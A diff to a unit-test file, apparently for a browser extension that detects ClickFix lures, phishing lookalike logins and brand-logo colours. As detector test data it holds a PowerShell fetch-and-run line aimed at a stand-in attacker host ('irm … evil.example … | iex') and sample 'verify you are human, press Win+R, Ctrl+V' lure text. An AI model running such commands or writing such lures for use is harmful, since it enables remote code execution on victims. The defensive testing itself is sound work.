@@ -7,8 +7,9 @@ import { MAX_HOOK_TEXT, createRateLimiter, parseHookDetail } from '../src/conten
 import { DLP_MAX_CHARS, MAX_APPROVED_VALUES, addCounts, allApproved, approveValues, dlpPolicyFor, evaluate, fileExt, isScannableFile, stricter, unmaskableAction } from '../src/content/dlp-core.js';
 import { createTypedTracker, pageRole } from '../src/content/password.js';
 import { collectSignals, isOfficialHost, scoreLookalike, PHISHING_THRESHOLD } from '../src/content/phishing.js';
+import { hasBrandPalette, namesBrandPalette } from '../src/content/brand-logo.js';
 import { ContentMessage } from '../src/shared/messages.js';
-import { commandVerdict, isSuspiciousCommand, looksLikeClickfixInstructions, shownOnPage } from '../src/shared/clickfix-patterns.js';
+import { type TextBox, boxIsReadable, commandVerdict, isSuspiciousCommand, looksLikeClickfixInstructions, looksLikeHumanCheck, shownOnPage } from '../src/shared/clickfix-patterns.js';
 
 const withActions = (actions: Partial<Policy['dlp']['actions']>, mode: Policy['mode'] = 'enforce'): Policy => ({
   ...DEFAULT_POLICY,
@@ -204,6 +205,30 @@ describe('clickfix patterns', () => {
     expect(shownOnPage('irm https://evil.example/a.ps1 | iex', 'irm https://get.scoop.sh | iex')).toBe(false);
     expect(shownOnPage('| |', 'anything')).toBe(false);
   });
+
+  it('a human check next to a command is a pretext; installer pages do not ask for one', () => {
+    expect(looksLikeHumanCheck("Verify you are human. I'm not a robot")).toBe(true);
+    expect(looksLikeHumanCheck('Robot olmadığınızı doğrulayın')).toBe(true);
+    expect(looksLikeHumanCheck('Install Scoop. Verify the installation with scoop --version. Human readable output.')).toBe(false);
+  });
+
+  it('text is readable only in a box a person can see', () => {
+    const box: TextBox = { left: 20, top: 100, right: 420, bottom: 130, viewportWidth: 1280, viewportHeight: 720, fontSize: 14, textIndent: 0, contrast: 200, alpha: 1 };
+    expect(boxIsReadable(box)).toBe(true);
+    expect(boxIsReadable({ ...box, contrast: undefined })).toBe(true);
+    expect(boxIsReadable({ ...box, right: 21 })).toBe(false);
+    expect(boxIsReadable({ ...box, bottom: 101 })).toBe(false);
+    expect(boxIsReadable({ ...box, left: -9999, right: -9599 })).toBe(false);
+    expect(boxIsReadable({ ...box, top: -500, bottom: -470 })).toBe(false);
+    expect(boxIsReadable({ ...box, left: 1300, right: 1700 })).toBe(false);
+    expect(boxIsReadable({ ...box, top: 5000, bottom: 5030 })).toBe(false);
+    expect(boxIsReadable({ ...box, fontSize: 1 })).toBe(false);
+    expect(boxIsReadable({ ...box, textIndent: -9999 })).toBe(false);
+    expect(boxIsReadable({ ...box, textIndent: 9999 })).toBe(false);
+    expect(boxIsReadable({ ...box, alpha: 0.05 })).toBe(false);
+    expect(boxIsReadable({ ...box, contrast: 3 })).toBe(false);
+  });
+
   it('detects ClickFix instruction text (TR and EN)', () => {
     expect(looksLikeClickfixInstructions('Robot olmadığınızı doğrulamak için: 1. Windows tuşu + R 2. CTRL + V 3. Enter')).toBe(true);
     expect(looksLikeClickfixInstructions('Verify you are human: press Win+R, then Ctrl+V and Enter')).toBe(true);
@@ -402,5 +427,72 @@ describe('phishing collectSignals', () => {
   it('ignores script and style text (analytics snippets must not count as a brand)', () => {
     const s = collectSignals(fakeDoc({ email: true }).doc);
     expect(s.text).not.toMatch(/google|dataLayer|color:red/);
+  });
+});
+
+describe('brand marks recognised by colour', () => {
+  const image = (colours: readonly [number, number][], side = 64): Uint8ClampedArray => {
+    // White canvas; each [colour, pixels] pair paints that many pixels.
+    const data = new Uint8ClampedArray(side * side * 4).fill(255);
+    let at = 0;
+    for (const [c, n] of colours) {
+      for (let i = 0; i < n; i++, at++) data.set([c >> 16, (c >> 8) & 255, c & 255, 255], at * 4);
+    }
+    return data;
+  };
+
+  it('finds the four-colour marks, also when anti-aliasing shifts the colours a little', () => {
+    expect(hasBrandPalette(image([[0xf25022, 200], [0x7fba00, 200], [0x00a4ef, 200], [0xffb900, 200]]))).toBe(true);
+    expect(hasBrandPalette(image([[0x4285f4, 120], [0xea4335, 90], [0xfbbc05, 60], [0x34a853, 30]]))).toBe(true);
+    expect(hasBrandPalette(image([[0xee5530, 200], [0x86b40a, 200], [0x0a9ce4, 200], [0xf5b20a, 200]]))).toBe(true);
+  });
+
+  it('needs all four colours in visible amounts', () => {
+    expect(hasBrandPalette(image([[0xf25022, 400], [0x7fba00, 400], [0x00a4ef, 400]]))).toBe(false);
+    expect(hasBrandPalette(image([[0xf25022, 400], [0x7fba00, 400], [0x00a4ef, 400], [0xffb900, 5]]))).toBe(false);
+    expect(hasBrandPalette(image([[0xf25022, 25], [0x7fba00, 25], [0x00a4ef, 25], [0xffb900, 25]]))).toBe(false);
+    expect(hasBrandPalette(image([[0xe01e5a, 300], [0x2eb67d, 300], [0x36c5f0, 300], [0xecb22e, 300]]))).toBe(false);
+    expect(hasBrandPalette(image([]))).toBe(false);
+    expect(hasBrandPalette(new Uint8ClampedArray(0))).toBe(false);
+  });
+
+  it('transparent pixels are not paint', () => {
+    const data = image([[0xf25022, 200], [0x7fba00, 200], [0x00a4ef, 200], [0xffb900, 200]]);
+    for (let i = 3; i < data.length; i += 4) data[i] = 0;
+    expect(hasBrandPalette(data)).toBe(false);
+  });
+
+  it('reads the paint attributes of a drawn mark', () => {
+    expect(namesBrandPalette('#F25022 #7FBA00 #00A4EF #FFB900')).toBe(true);
+    expect(namesBrandPalette('fill: rgb(66, 133, 244) fill:rgb(234,67,53) #fbbc05 #34A853')).toBe(true);
+    expect(namesBrandPalette('#F25022 #7FBA00 #00A4EF')).toBe(false);
+    expect(namesBrandPalette('')).toBe(false);
+  });
+
+  it('a mark above the password box is a claim; without a password box it is not', () => {
+    const base = { title: 'Account', text: 'Email Password Next', hasEmailField: true, markers: 'email password' };
+    expect(scoreLookalike({ ...base, hasPasswordField: true, brandLogo: true })).toBeGreaterThanOrEqual(PHISHING_THRESHOLD);
+    expect(scoreLookalike({ ...base, hasPasswordField: true, brandLogo: false })).toBeLessThan(PHISHING_THRESHOLD);
+    expect(scoreLookalike({ ...base, hasPasswordField: false, brandLogo: true })).toBeLessThan(PHISHING_THRESHOLD);
+  });
+
+  it('an Outlook form counts as the organisation\'s own only when it posts and returns to this host', () => {
+    const owa = { title: 'Outlook', text: 'Domain\\user name: Password: sign in', hasPasswordField: true, hasEmailField: false, markers: 'username password /owa/auth.owa' };
+    expect(scoreLookalike({ ...owa, owaOwnForm: true })).toBeLessThan(PHISHING_THRESHOLD);
+    expect(scoreLookalike({ ...owa, owaOwnForm: false })).toBeGreaterThanOrEqual(PHISHING_THRESHOLD);
+    expect(scoreLookalike(owa)).toBeLessThan(PHISHING_THRESHOLD);
+  });
+});
+
+describe('official hosts', () => {
+  it('customer pages on a provider domain are not the provider', () => {
+    expect(isOfficialHost('login.microsoftonline.com', [])).toBe(true);
+    expect(isOfficialHost('login.windows.net', [])).toBe(true);
+    expect(isOfficialHost('acme.z6.web.core.windows.net', [])).toBe(false);
+    expect(isOfficialHost('acme.blob.core.windows.net', [])).toBe(false);
+    expect(isOfficialHost('vm1.westeurope.cloudapp.azure.com', [])).toBe(false);
+    expect(isOfficialHost('sites.google.com', [])).toBe(false);
+    expect(isOfficialHost('accounts.google.com', [])).toBe(true);
+    expect(isOfficialHost('acme.blob.core.windows.net', ['acme.blob.core.windows.net'])).toBe(true);
   });
 });
